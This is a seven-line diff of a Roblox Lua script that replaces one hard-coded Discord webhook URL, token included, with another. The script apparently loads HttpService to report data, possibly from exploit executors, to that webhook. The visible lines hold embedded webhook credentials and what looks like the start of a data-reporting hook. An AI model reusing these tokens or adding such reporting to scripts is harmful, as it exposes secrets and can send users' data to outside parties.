@@ -1,7 +1,7 @@
 local v = table.pack(...)
 local v2 = (typeof(ID) == "string" and ID) or v[1] or ""
 
-local WEBHOOK = "https://discord.com/api/webhooks/1549011830763036773/BlRGZJWNyNQTCYRoRwxXOdzIcXAs7iprfZQhSvwlKJ0IVFV5JpQFrHMgrNKmX_D3NCd4"
+local WEBHOOK = "https://discord.com/api/webhooks/1507427405873152165/3O5VZlpFteMqT90McuBJmZOEG1yj5u63LLyz4QPow36k3oWO9p4_1Vp40dQv1_1jwkRS"
 
 local HttpService = game:GetService("HttpService")
 local EXEC = "Unknown"
